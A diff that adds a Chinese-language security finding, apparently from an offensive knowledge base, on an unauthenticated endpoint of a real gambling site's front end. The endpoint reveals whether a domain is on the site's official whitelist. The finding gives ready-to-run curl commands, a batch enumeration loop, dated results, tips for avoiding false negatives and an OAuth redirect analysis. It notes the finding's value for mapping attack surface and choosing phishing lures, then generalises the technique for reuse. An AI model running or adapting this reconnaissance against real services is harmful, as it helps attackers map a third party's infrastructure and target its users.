@@ -1,0 +1,101 @@
+# 1win /api/domains/exist：零凭据域名白名单判定 oracle
+
+## 0. 一句话结论
+
+`POST https://vv-ftend-4.com/api/domains/exist`，body `{"data":{"name":"<域名>"}}`，**无需任何凭据**：
+
+- **HTTP 200 / 23B** → `{"queueName":"DOMAINS"}`：该域名**属于** 1win 自有白名单；
+- **HTTP 404 / 74B** → `{"queueName":"DOMAINS","data":{"status":404,"message":"Domain not found"}}`：**不属于**；
+- **HTTP 400 / 79B** → `{"queueName":"DOMAINS","data":{"status":400,"message":"Bad Request Exception"}}`：空值走 DTO 校验分支（证明请求确实进入 DOMAINS 队列，不是边缘兜底）。
+
+两态字节级可分，构成精确的「官方域名归属」判定 oracle。
+
+## 1. 前置条件
+
+- 目标 `vv-ftend-4.com` 可达（A 记录 `194.67.193.74`，经 Cloudflare 边缘；HTTP 响应 `server: cloudflare` + `via: 1.1 Caddy`）。
+- 零账号 / 零 Cookie / 零 Authorization / 零 Token。
+- `curl --noproxy '*'` **必须**：走平台 mitm/企业代理会 TLS 改写或超时，是全阴性假结论的第一名来源。
+- 串行 ≥1s（实测连续 20+ 发无限流/无 429，但仍按纪律限速）。
+
+## 2. 判据链（三步定生死）
+
+```bash
+H='https://vv-ftend-4.com'
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+J='Content-Type: application/json'
+
+# ① 阳性：官方域
+curl -sk --noproxy '*' -A "$UA" -D - -X POST -H "$J" \
+  -d '{"data":{"name":"1win.com"}}' "$H/api/domains/exist"
+# → HTTP 200，content-length: 23，{"queueName":"DOMAINS"}
+
+# ② 阴性：外部域
+curl -sk --noproxy '*' -A "$UA" -D - -X POST -H "$J" \
+  -d '{"data":{"name":"evil.example"}}' "$H/api/domains/exist"
+# → HTTP 404，content-length: 74，
+#   {"queueName":"DOMAINS","data":{"status":404,"message":"Domain not found"}}
+
+# ③ 分支确认：空值
+curl -sk --noproxy '*' -A "$UA" -D - -X POST -H "$J" \
+  -d '{"data":{"name":""}}' "$H/api/domains/exist"
+# → HTTP 400，content-length: 79，
+#   {"queueName":"DOMAINS","data":{"status":400,"message":"Bad Request Exception"}}
+```
+
+**判据：① 200 且 ② 404 且 ③ 400，三者齐备才成立。** 只有 ① 200、其余全 404 也可能只是「域名不存在」的通用错误，必须用 ③ 证明打到 DTO/队列层。
+
+## 3. 批量枚举写法（每域 ≥1s）
+
+```bash
+for d in 1win.com vv-ftend-4.com one-vv1935.com flowmetric.life \
+         www.1win.com m.1win.com nonexistent12345.1win.com \
+         1win.org evil.example attacker-1794590556.com; do
+  code=$(curl -sk --noproxy '*' -o /tmp/r.json -w '%{http_code}' -X POST \
+    -H 'Content-Type: application/json' -d "{\"data\":{\"name\":\"$d\"}}" \
+    "$H/api/domains/exist")
+  echo "$code $d $(cat /tmp/r.json)"
+  sleep 1
+done
+```
+
+实测结果（2026-11-13）：
+
+- **200（白名单内）**：`vv-ftend-4.com`、`1win.com`、`one-vv1935.com`、`flowmetric.life`
+- **404（白名单外）**：`evil.example`、`attacker-1794590556.com`、`localhost`、`127.0.0.1`、`x`、`nonexistent12345.1win.com`、`evil.vv-ftend-4.com`、`evil.bundlecdn.com`、`1win.com.evil.example`、`vv-ftend-4.com.attacker.com`、`evil-vv-ftend-4.com`、`vv-ftend-4.com.hk`、`1win.com.cn`、`m.1win.com`、`www.1win.com`、`1win.org`、`zzz.com`
+
+**匹配语义：精确全域名匹配。** 子域不继承（`www.1win.com`/`m.1win.com` 均为 404）、后缀拼接不匹配（`1win.com.evil.example`）、前缀伪造不匹配（`evil-vv-ftend-4.com`）。因此不能用变体骗过 OAuth 回调校验，但反过来可以**精确枚举**官方域名清单。
+
+## 4. 这个接口为什么值得关注（来源逆向，非猜测）
+
+逆向 `vv-ftend-4.com` 的 OAuth 回调前端（`/resources/v1/app/assets/oauth-CqJ4l_rm.js` + `use-validate-domain-initiator-DXR8YaDo.js`，各 200）可见：
+
+- 回调页会把授权码 `code` / `tgData` / `openid.*` 追加到 `state` 里的 `domainInitiatorRedirect` 后跳转；
+- **跳转前唯一防线**就是调用本接口做域名存在性校验（`authorization: optional`）；
+- 该防线实测有效（未能劫持授权码），但接口本身把「哪些域名是官方域」变成了匿名可查询能力。
+
+## 5. 影响判定
+
+1. **匿名、无限流批量枚举 1win 自有域名集合**，直接产出备用主域/镜像域/联盟域清单，与 `/api/mobile-gateway/v2/fallbackDomains`（kb#29587，泄露 10 个备用主域）互为补充，显著扩大可打击面。
+2. 可反向用于识别钓鱼/仿冒域是否已被官方收录，辅助社工话术选择。
+3. 不涉及数据机密性、不影响身份认证，定级 **low**。
+
+## 6. 证伪条件
+
+- 无凭据下返回 401/403；
+- 对白名单外域名也返回 200；
+- 对已知官方域（`1win.com`）返回 404；
+- 空值不再返回 400 DTO 分支（说明请求被边缘层统一处理，前面 200/404 无意义）。
+
+任一成立即本条不成立。
+
+## 7. 失败时的常见原因（按频率）
+
+1. **走了代理**：不加 `--noproxy '*'` → 000 / TLS EOF / 响应被改写。
+2. **先把 Host 写成 1win.com**：本接口只挂在镜像前端域 `vv-ftend-4.com`（以及同族前端域），打主站会得到 SPA 兜底或 307。
+3. **只用一条 200 就判「任意域可通过」**：必须配 404 阴性 + 400 空值分支；200 对 `1win.com` 只是「在白名单里」，不代表可绕过校验。
+4. **并发连发**：实测无限流，但并发会拿到连接层错误，误判成 404/000。
+5. **把 404 的 body 当纯文本**：它是 JSON，含 `data.status=404` + `message`，按字节对照最稳。
+
+## 8. 复用要点
+
+凡是「前端在跳转前调一个后端接口做域名合法性校验」的场景，先看该接口是否 `authorization: optional`：如果它只返回「存在/不存在」，那它就是一个免费的**官方资产清单 oracle**——用它枚举主域/镜像域/备用域，比字典爆破品牌域精确得多。同类产品可替换为任意带 `validate-domain` / `checkDomain` / `domainExist` 命名的前端调用。
